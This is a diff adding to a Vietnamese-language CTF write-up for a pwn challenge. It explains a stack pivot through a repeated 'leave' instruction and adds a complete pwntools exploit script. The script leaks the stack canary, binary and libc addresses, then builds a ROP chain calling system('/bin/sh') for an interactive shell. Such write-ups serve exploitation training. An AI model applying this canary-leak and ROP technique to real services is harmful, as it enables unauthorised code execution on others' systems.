@@ -867,3 +867,99 @@ log,info("LIBC BASE: " + hex(libc.address))
 - Nhờ việc Pivot Stack sang vùng khác để leak libc, em cũng nảy ra ý tưởng về việc Pivot Stack để nhảy vào đúng chuỗi ROP
 - Cụ thể là thay vì em nhập chuỗi ROP ở saved-rip thì nếu em nhập sẵn luôn chuỗi ROP ở buffer, rồi Pivot tới vị trí mà làm sao cho saved-rip trỏ tới ngay đúng vị trí đầu buffer đang chứa chuỗi ROP.
 
+<img width="835" height="677" alt="Screenshot 2026-12-27 023159" src="https://github.com/user-attachments/assets/8b00b96c-0020-46b2-8299-62647d36e938" />
+
+<img width="470" height="42" alt="Screenshot 2026-12-27 023430" src="https://github.com/user-attachments/assets/9c524eaa-ab01-4f26-bf39-a7a9de17727d" />
+
+- Em sẽ tính offset và ghi đè saved-rbp ở lần read thứ 2
+
+<img width="930" height="325" alt="Screenshot 2026-12-27 024632" src="https://github.com/user-attachments/assets/aba74a3c-a4f2-4101-bb8b-0b5870018120" />
+
+- Ở ngay phía dưới rbp là địa chỉ binary nữa, giờ em chỉ cần ghi đè saved-rbp thành vị trí mới, rồi ghi đè saved-rip phía dưới thành lệnh leave trong hàm gift() nữa
+- Khi leave lần 1 ở cuối hàm gift(), nó sẽ nhảy vào saved-rip đã bị ghi đè thành leave -> leave lần thứ 2
+
+<img width="1562" height="927" alt="Screenshot 2026-12-27 031421" src="https://github.com/user-attachments/assets/6388ebc0-bbb9-42e3-b0e6-25c85ca7073f" />
+
+<img width="1652" height="937" alt="Screenshot 2026-12-27 031837" src="https://github.com/user-attachments/assets/bd50702e-ff50-4a1a-a5d7-bf0bad3e0198" />
+
+### RETURN TO SYSTEM
+
+```py
+### RETURN TO SYSTEM
+pop_rdi = 0x000000000003d61d + libc.address
+payload = p64(pop_rdi) + p64(next(libc.search(b'/bin/sh')))
+payload += p64(libc.sym['system'])
+payload += p64(canary)
+payload += p64(saved_rbp + 0x98)
+payload += p64(exe.address + 0x12a0)
+p.sendafter(b'> ', payload)
+
+```
+
+
+# Script
+```py
+#!/usr/bin/env python3
+
+from pwn import *
+
+exe = ELF("./a_gift_for_AT23_revenge_patched",checksec=False)
+libc = ELF("./libc.so.6",checksec=False)
+ld = ELF("./ld-2.44.so",checksec=False)
+
+context.binary = exe
+
+
+
+if args.LOCAL:
+    p = process([exe.path])
+    if args.GDB:
+        gdb.attach(p,gdbscript='''
+            b*gift+147
+            c
+            ''')
+else:
+    p = remote("addr", 1337)
+
+### CANARY LEAK
+p.sendafter(b'> ',b'A'*25)
+p.recvuntil(b'A'*25)
+canary = u64(b'\x00' + p.recvn(7))
+log.info("CANARY: " + hex(canary))
+saved_rbp = u64(p.recvn(6) + b'\x00\x00' )
+log.info("STACK LEAK SAVED RBP: " + hex(saved_rbp))
+
+### RETURN TO MAIN
+p.sendafter(b'> ',b'A'*24 + p64(canary) + p64(saved_rbp) + p8(0xa2))
+
+### LEAK BINARY
+p.sendafter(b'> ', b'A'*40)
+p.recvuntil(b'A'*40)
+binary_leak = u64(p.recvn(6) + b'\x00\x00')
+log.info("BINARY LEAK: " + hex(binary_leak))
+exe.address = binary_leak - 0x12b0
+
+
+### STACK PIVOT
+payload = b'B'*24 + p64(canary) + p64(saved_rbp+0xc0) + p8(0x2d)
+p.sendafter(b'> ', payload)
+
+### LEAK LIBC
+p.send(b'A'*24)
+p.recvuntil(b'A'*24)
+libc_leak = u64(p.recvn(6) + b'\x00\x00')
+log,info("LIBC LEAK: " + hex(libc_leak))
+libc.address = libc_leak - 0x2a758
+log,info("LIBC BASE: " + hex(libc.address))
+
+### RETURN TO SYSTEM
+pop_rdi = 0x000000000003d61d + libc.address
+payload = p64(pop_rdi) + p64(next(libc.search(b'/bin/sh')))
+payload += p64(libc.sym['system'])
+payload += p64(canary)
+payload += p64(saved_rbp + 0x98)
+payload += p64(exe.address + 0x12a0)
+p.sendafter(b'> ', payload)
+
+p.interactive()
+```
